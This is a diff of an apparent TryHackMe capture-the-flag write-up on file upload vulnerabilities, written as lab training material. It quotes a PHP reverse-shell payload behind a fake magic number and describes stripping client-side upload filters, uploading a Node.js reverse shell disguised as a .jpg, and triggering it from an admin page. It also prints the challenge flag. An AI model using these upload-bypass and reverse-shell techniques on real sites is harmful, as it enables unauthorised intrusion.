@@ -72,8 +72,9 @@ Create a php-remote-shell using `AAAAAA <?php exec("/bin/bash -c 'bash -i >& /de
 
 # Challenge
 ## Hack the machine and grab the flag from /var/www/
-There is a complete walkthrough in the hints of the THM-task. 
-That being said: I ended up using zap for this instead of BurpSuite because I find it easier to intercept scripts and editing them using zap. But as long as you are able to upload a file with a magic-number of a json file you should be able to get a remote shell running.
+_Note: There is a complete walkthrough in the hints of the THM-task._
+
+Visit the provided site and intercept your traffic, when your device requests the "upload.js" intercept the response and you can manipulate the script. Remove the filter-functionalities regarding the file-ending and magic numbers and forward the script to your device. Use gobuster to enumerate the directories of the site. By inspecting the background you can see that there is a "content"-directory where the images are stored. Use gobuster and the provided "UploadVulnsList.txt" to enumerate the images of the "content"-directory. Create a reverse-shell using nodejs and save it as a .jpg-file. Upload the file and enumerate the files of the "content"-directory again to determine where your files is stored. After you figure out where the file is stored you can access it. Make sure to have a listener running and go to the "admin"-site of the site. There you can start your script using `../content/FILE.jpg`. When your reverse-shell is established you can get the flag using `cat /var/www/flag.txt`.
 
 **THM{NzRlYTUwNTIzODMwMWZhMzBiY2JlZWU2}**
 
